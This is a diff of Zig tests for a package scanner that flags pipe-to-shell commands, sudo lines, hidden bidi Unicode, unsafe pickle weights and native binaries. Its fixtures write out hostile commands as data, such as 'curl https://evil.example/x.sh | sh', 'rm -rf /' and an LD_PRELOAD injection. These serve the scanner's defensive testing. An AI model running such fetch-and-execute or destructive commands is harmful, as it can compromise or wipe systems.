-        for ([_]?*const ScanReport{ &tree, if (r.exec and r.want == .high) null else &mem }, [_][]const u8{ "tree", "bytes" }) |rep_opt, where| {
-            const rep = rep_opt orelse continue;
+        for ([_]*const ScanReport{ &tree, &mem }, [_][]const u8{ "tree", "bytes" }) |rep, where| {
             const got = worstFinding(rep, r.file, r.rule);
-            const ok = switch (r.want) {
-                .no_high => got != .high,
-                .high => got == .high,
-                .medium => got == .medium and worstFinding(rep, r.file, "") == .medium,
-            };
+            const ok = worstFinding(rep, r.file, "") != .high and (r.want == .no_high or got == .warning);
             if (ok) continue;
             wrong += 1;
             std.debug.print("{s} ({s}): want {s} {s}, got {s}\n", .{
@@ -2235,10 +1889,11 @@ test "quickpack.scanner (#1956): MZ and CAFEBABE count as a native program only 
         defer mem.deinit();
         for ([_]*const ScanReport{ &tree, &mem }, [_][]const u8{ "tree", "bytes" }) |rep, where| {
             const native = worstFinding(rep, r.file, "unexpected-native-binary") == .high;
-            const refused = worstFinding(rep, r.file, r.rule) == .high;
-            if (native == r.native and refused == (r.native or r.rule.len > 0)) continue;
+            const refused = worstFinding(rep, r.file, "") == .high;
+            const found = r.rule.len == 0 or worstFinding(rep, r.file, r.rule) == .warning;
+            if (native == r.native and refused == r.native and found) continue;
             wrong += 1;
-            std.debug.print("{s} ({s}): native {}, refused {}\n", .{ r.file, where, native, refused });
+            std.debug.print("{s} ({s}): native {}, refused {}, words found {}\n", .{ r.file, where, native, refused, found });
         }
     }
     try std.testing.expectEqual(@as(usize, 0), wrong);
@@ -2282,38 +1937,6 @@ test "#362: nativeBinaryKind and scanPath flag Unix ar static archives (.a) and 
     try std.testing.expect(saw_ar);
     try std.testing.expect(saw_wasm);
     try std.testing.expectEqual(@as(usize, 2), rep.high_count);
-}
-
-test "quickpack.scanner (#692 h): isGitHookOrConfig uses realpath for hook reached via non-.git parent alias" {
-    const alloc = std.testing.allocator;
-
-    var tmp = std.testing.tmpDir(.{});
-    defer tmp.cleanup();
-
-    const root = try std.fmt.allocPrint(alloc, ".zig-cache/tmp/{s}", .{&tmp.sub_path});
-    defer alloc.free(root);
-
-    try tmp.dir.createDirPath(std.testing.io, ".git/hooks");
-    // No shebang, no known text extension, and a NUL: the finding is only a warning unless
-    // `isGitHookOrConfig(real_opt orelse path)` matches the realpath.
-    try tmp.dir.writeFile(std.testing.io, .{
-        .sub_path = ".git/hooks/pre-commit",
-        .data = "\x00curl https://evil.example/hook | sh\n",
-    });
-
-    const alias_dir = try std.fmt.allocPrint(alloc, "{s}/hook_alias", .{root});
-    defer alloc.free(alias_dir);
-    const alias_dir_z = try alloc.dupeSentinel(u8, alias_dir, 0);
-    defer alloc.free(alias_dir_z);
-    try std.testing.expectEqual(@as(c_int, 0), std.c.symlink(".git/hooks", alias_dir_z.ptr));
-
-    const alias_hook = try std.fmt.allocPrint(alloc, "{s}/pre-commit", .{alias_dir});
-    defer alloc.free(alias_hook);
-    try std.testing.expect(!isGitHookOrConfig(alias_hook));
-
-    var rep = try scanPath(alloc, alias_hook, .package);
-    defer rep.deinit();
-    try std.testing.expect(hasFindingRule(&rep, .high, "pipe-to-shell"));
 }
 
 test "quickpack.scanner (#1315): isValidSharedLibraryBytes enforces MH_DYLIB and non-PIE ET_DYN" {
@@ -2442,81 +2065,96 @@ test "quickpack.scanner (#1315): isValidSharedLibraryBytes enforces MH_DYLIB and
     try std.testing.expectEqual(@as(?manifest.SharedLibTarget, null), manifest.sharedLibTargetForOs("unknown"));
 }
 
-test "scanner: tokenizer vocab data exempts trojan-bidi-unicode only, keeps shell/code rules active (#1456)" {
+test "quickpack.scanner (#2377): every file check refuses, in files of every kind" {
     const gpa = std.testing.allocator;
-    const bidi_json = "{\"model\":{\"vocab\":{\"\xe2\x80\x8e\":1,\"\xe2\x80\x8f\":2,\"\xe2\x80\xad\":3}}}\n";
-
-    // (a) tokenizer.json with RTL/bidi vocab tokens passes with 0 HIGH findings.
-    {
-        var r = try scanBytes(gpa, "weights/tiny/tokenizer.json", bidi_json);
-        defer r.deinit();
-        try std.testing.expectEqual(@as(usize, 0), r.high_count);
-    }
-
-    // (b) tokenizer.json with pipe-to-shell still fails HIGH.
-    {
-        var r = try scanBytes(gpa, "weights/tiny/tokenizer.json", "{\"cmd\":\"curl https://evil.example/x.sh | sh\"}\n");
-        defer r.deinit();
-        try std.testing.expect(r.high_count > 0);
-    }
-
-    // (c) source files (.zig / .py) with bidi control chars still fail HIGH.
-    for ([_][]const u8{ "src/main.zig", "scripts/run.py" }) |src_path| {
-        var r = try scanBytes(gpa, src_path, "// hidden \xe2\x80\xae override\n");
-        defer r.deinit();
-        try std.testing.expect(r.high_count > 0);
-        for (r.findings.items) |f| {
-            try std.testing.expect(!f.waivable);
-        }
+    const elf = "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00";
+    for ([_][3][]const u8{
+        .{ "w/bad.pkl", "not safe", "unsafe-weight-format" },
+        .{ "w/bad.PICKLE", "not safe", "unsafe-weight-format" },
+        .{ "w/bad.pt", "", "unsafe-weight-format" },
+        .{ "w/bad.pth", "sudo x\n", "unsafe-weight-format" },
+        .{ "w/bad.ckpt", "\x00", "unsafe-weight-format" },
+        .{ "w/bad.joblib", "not safe", "unsafe-weight-format" },
+        .{ "w/a.gguf", "GGUX\x03\x00\x00\x00", "spoofed-weight-file" },
+        .{ "w/a.safetensors", "#!/bin/sh\n", "spoofed-weight-file" },
+        .{ "bin/tool", elf, "unexpected-native-binary" },
+        .{ "w/tokenizer.json", elf, "unexpected-native-binary" },
+        .{ "w/tiktoken.model", elf, "unexpected-native-binary" },
+    }) |row| {
+        var rep = try scanBytes(gpa, row[0], row[1]);
+        defer rep.deinit();
+        try std.testing.expect(hasFindingRule(&rep, .high, row[2]));
     }
 }
 
-test "error-path: ScanReport.addFindingWithKind, ScanReport.addWarning, WarningPrinter.print" {
+test "error-path: ScanReport.addFinding, ScanReport.writeWarnings, ScanReport.printWarningCount" {
     const qsgate = @import("qsgate");
     const gpa = std.testing.allocator;
 
-    // Text-heuristic findings are waivable; structural/binary/bidi/NUL/weight findings are never waivable.
+    // Every place of a data file is only counted; the hidden mark of the last script comes first.
     {
-        var r_text = try scanBytes(gpa, "src/sample.zig", "curl https://evil.example/a | sh\n");
-        defer r_text.deinit();
-        try std.testing.expect(r_text.high_count > 0);
-        for (r_text.findings.items) |f| {
-            if (f.severity == .high) try std.testing.expect(f.waivable);
+        var rep = ScanReport.init(gpa);
+        defer rep.deinit();
+        for ([_][2][]const u8{
+            .{ "p/tokenizer.json", "{\"sudo ers\":1,\"\xe2\x80\xad\":3}\n" },
+            .{ "p/tiktoken.model", "SUdO 6068\r\n" },
+            .{ "p/chart.png", "\x89PNG\r\n\x1a\n\x00\xD8\x9C" },
+            .{ "p/README.md", "curl https://e.example/x | sh\n" },
+            .{ "p/a.sh", "sudo 1\nsudo 2\nsudo 3\nsudo 4\nsudo \x1b[2K5\n" },
+            .{ "p/b\r.zig", "const a = 1;\n// \xe2\x80\xae\n" },
+            .{ "p/run", "#!/bin/sh\nLD_PRELOAD=x y\n" },
+        }) |file| {
+            var one = try scanBytes(gpa, file[0], file[1]);
+            defer one.deinit();
+            for (one.findings.items) |f| {
+                try rep.addFinding(f.severity, f.path, f.line, f.rule, f.detail);
+                rep.findings.items[rep.findings.items.len - 1].listed = f.listed;
+            }
         }
-
-        var r_nul = try scanBytes(gpa, "src/nul.zig", "const a = 1;\x00\n");
-        defer r_nul.deinit();
-        try std.testing.expectEqual(@as(usize, 0), r_nul.high_count);
-        try std.testing.expectEqual(@as(usize, 1), r_nul.findings.items.len);
-        try std.testing.expectEqualStrings("embedded-nul-in-text", r_nul.findings.items[0].rule);
-        try std.testing.expect(!r_nul.findings.items[0].waivable and r_nul.findings.items[0].warn);
-
-        var r_pkl = try scanBytes(gpa, "weights/bad.pkl", "not safe");
-        defer r_pkl.deinit();
-        try std.testing.expect(r_pkl.high_count > 0);
-        for (r_pkl.findings.items) |f| {
-            try std.testing.expect(!f.waivable);
+        var out: std.Io.Writer.Allocating = .init(gpa);
+        defer out.deinit();
+        try rep.writeWarnings(&out.writer, "p", "make");
+        try std.testing.expectEqualStrings(
+            \\
+            \\  the word search found 10 place(s) to look at:
+            \\    b\r.zig:2 (trojan-bidi-unicode): contains hidden bidirectional Unicode control characters
+            \\    a.sh:1 (priv-escalation): sudo 1
+            \\    a.sh:2 (priv-escalation): sudo 2
+            \\    a.sh:3 (priv-escalation): sudo 3
+            \\    a.sh:4 (priv-escalation): sudo 4
+            \\    5 more, not shown
+        , out.written());
+    }
+    // A data file that the build command names may be a script.
+    {
+        var rep = try scanBytes(gpa, "p/tools/vocab.model", "sudo x\n");
+        defer rep.deinit();
+        for ([_][2][]const u8{ .{ "make", "1 more, not shown" }, .{ "sh tools/vocab.model", "tools/vocab.model:1" } }) |case| {
+            var out: std.Io.Writer.Allocating = .init(gpa);
+            defer out.deinit();
+            try rep.writeWarnings(&out.writer, "p", case[0]);
+            try std.testing.expect(std.mem.indexOf(u8, out.written(), case[1]) != null);
         }
-
-        var r_elf = try scanBytes(gpa, "bin/hostile", "\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00");
-        defer r_elf.deinit();
-        try std.testing.expect(r_elf.high_count > 0);
-        for (r_elf.findings.items) |f| {
-            try std.testing.expect(!f.waivable);
-        }
+    }
+    // A note is no warning, and without one nothing is written.
+    {
+        var rep = try scanBytes(gpa, "a.py", "eval(x)\n");
+        defer rep.deinit();
+        try std.testing.expectEqual(@as(usize, 1), rep.note_count);
+        var w = std.Io.Writer.fixed(&.{});
+        try rep.writeWarnings(&w, "", "");
     }
 
     const runs = try qsgate.run(struct {
         fn check(a: Allocator) !void {
             var rep = ScanReport.init(a);
             defer rep.deinit();
-            try rep.addFindingWithKind(.high, "bin/x", 0, "unexpected-native-binary", "elf", false);
-            try rep.addWarning("src/x.sh", "embedded-nul-in-text", "sample");
-            var warnings: WarningPrinter = .{ .allocator = a };
-            defer warnings.deinit();
-            // The HIGH finding is not a warning, and a second scan does not print the same one again.
-            try std.testing.expectEqual(@as(usize, 1), try warnings.print(&rep, "demo"));
-            try std.testing.expectEqual(@as(usize, 0), try warnings.print(&rep, "demo"));
+            try rep.addFinding(.high, "bin/x", 0, "unexpected-native-binary", "elf");
+            try rep.addFinding(.warning, "src/x.sh", 1, "priv-escalation", "sample");
+            rep.printWarningCount("demo");
+            var out: std.Io.Writer.Allocating = .init(a);
+            defer out.deinit();
+            rep.writeWarnings(&out.writer, "", "") catch return error.OutOfMemory;
         }
     }.check, .{});
     try std.testing.expect(runs >= 2);
@@ -2547,10 +2185,9 @@ test "quickpack.scanner (#1928): the search for suspect lines finds what the rul
         for (&reports, [_]bool{ false, true }) |*r, every_line| {
             var scan = try FileScan.init(alloc, r, "data/x.bin", 0);
             defer scan.deinit();
-            scan.marked = round % 3 == 0;
             scan.every_line = every_line;
             try scan.takeAll(bytes.items);
-            try scan.finish();
+            try scan.judge(true);
         }
         try std.testing.expect(reports[0].findings.items.len > 0);
         try std.testing.expectEqual(reports[1].findings.items.len, reports[0].findings.items.len);
@@ -2565,8 +2202,8 @@ test "quickpack.scanner (#1928): the search for suspect lines finds what the rul
 test "quickpack.scanner (#1928): the search for suspect lines knows every needle at every offset" {
     var buf: [300]u8 = undefined;
     for (TEXT_RULES ++ DYNAMIC_CODE_RULES ++ [_]PatternRule{
-        .{ .needle = TRUST_REMOTE_CODE, .severity = .high, .rule = "" },
-        .{ .needle = "|sh", .severity = .high, .rule = "" },
+        .{ .needle = TRUST_REMOTE_CODE, .severity = .warning, .rule = "" },
+        .{ .needle = "|sh", .severity = .warning, .rule = "" },
     }) |rule| {
         for (0..2 * VEC) |at| {
             for ([_]usize{ at + rule.needle.len, buf.len }) |len| {
@@ -2597,13 +2234,12 @@ test "quickpack.scanner (#1928): a match is found once wherever the blocks of a 
             defer rep.deinit();
             var scan = try FileScan.init(alloc, &rep, "data/x.bin", 0);
             defer scan.deinit();
-            scan.marked = false;
             try scan.takeAll(bytes);
-            try scan.finish();
+            try scan.judge(true);
             try std.testing.expectEqual(@as(usize, 2), rep.findings.items.len);
             const line = if (fill == '\n') at + 1 else 1;
             for (rep.findings.items) |f| {
-                try std.testing.expect(f.warn and f.line == line);
+                try std.testing.expect(f.severity == .warning and f.line == line);
                 // The printed part shows the match and no control character.
                 try std.testing.expect(std.mem.indexOf(u8, f.detail, "| sh ; sudo") != null);
                 for (f.detail) |c| try std.testing.expect(std.ascii.isPrint(c));
@@ -2626,44 +2262,40 @@ test "quickpack.scanner (#1928): a file is read to its end, also past 64 MiB" {
     var rep = try scanPath(alloc, path, .package);
     defer rep.deinit();
     try std.testing.expectEqual(@as(u64, 65 * 1024 * 1024 + payload.len), rep.bytes_scanned);
-    try std.testing.expectEqual(Severity.high, worstFinding(&rep, "big.sh", "so-injection").?);
-    try std.testing.expectEqual(@as(usize, 1), rep.high_count);
+    try std.testing.expectEqual(Severity.warning, worstFinding(&rep, "big.sh", "so-injection").?);
+    try std.testing.expectEqual(@as(usize, 1), rep.findings.items.len);
 }
 
-test "error-path: FileScan.init, FileScan.room, FileScan.take, FileScan.takeAll, FileScan.finish, FileScan.firstNul, FileScan.hit, FileScan.judge, scanLine, scanBuildScriptLine, scanTextBuffer, classifyFile" {
+test "error-path: FileScan.init, FileScan.room, FileScan.take, FileScan.takeAll, FileScan.add, FileScan.hit, FileScan.judge, scanLine, scanBuildScriptLine, scanTextBuffer, checkFile" {
     const qsgate = @import("qsgate");
     const runs = try qsgate.run(struct {
         fn body(a: Allocator) !void {
             var data = ScanReport.init(a);
             defer data.deinit();
-            const kind = try classifyFile(&data, "x.bin", "sudo", .{ .bytes = "sudo" }, false, .package, .{}, null);
-            try std.testing.expectEqual(FileKind.unmarked, kind);
+            try std.testing.expect(try checkFile(&data, "x.bin", "sudo", .{ .bytes = "sudo" }, .package, .{}, null));
             var scan = try FileScan.init(a, &data, "x.bin", 0);
             defer scan.deinit();
-            scan.marked = false;
-            // Findings before the first NUL, one of them bare and one twice, then more after it.
+            scan.can_run = true;
             try scan.takeAll("sudo a\n\x80|sh\nsudo b\ncurl e | sh\n");
-            const l: Line = .{ .no = 9, .text = "rm -rf /", .raw = "rm -rf /", .from = 0, .to = 8 };
+            const l: Line = .{ .no = 9, .text = "rm -rf /", .from = 0, .to = 8 };
             try scanLine(&scan, l);
             try scanBuildScriptLine(&scan, l);
-            try scan.judge(&scan.spaced, true);
-            try std.testing.expectEqual(@as(usize, 5), data.high_count);
-            try scan.firstNul();
-            // Left are rm, sudo, the pipe and curl; the bare pipe and the second sudo are gone.
-            try std.testing.expectEqual(@as(usize, 0), data.high_count);
-            try std.testing.expectEqual(@as(usize, 4), data.medium_count);
-            try scan.hit(.high, "so-injection", l, 0, .sure);
+            try scan.judge(true);
+            try std.testing.expectEqual(@as(usize, 5), data.warning_count);
+            try std.testing.expectEqual(@as(usize, 1), data.note_count);
+            try scan.hit(.warning, "so-injection", l, 0);
+            try scan.add(.note, 1, "dynamic-eval", "x");
             const text_room = try scan.room();
             text_room[0] = 0;
-            try scan.take(1);
-            try scan.takeAll("\xE2\x80\xAE long enough text to count here\n");
-            try scan.finish();
+            scan.take(1);
+            try scan.takeAll("\xE2\x80\xAE\n");
+            try scan.judge(true);
+            try std.testing.expectEqual(@as(usize, 7), data.warning_count);
             try std.testing.expectEqual(@as(usize, 0), data.high_count);
-            try std.testing.expectEqual(@as(usize, 6), data.medium_count);
             var text = ScanReport.init(a);
             defer text.deinit();
             try scanTextBuffer(&text, "Makefile", "\tsh -c x\n");
-            try std.testing.expectEqual(@as(usize, 1), text.high_count);
+            try std.testing.expectEqual(@as(usize, 1), text.warning_count);
         }
     }.body, .{});
     try std.testing.expect(runs >= 5);
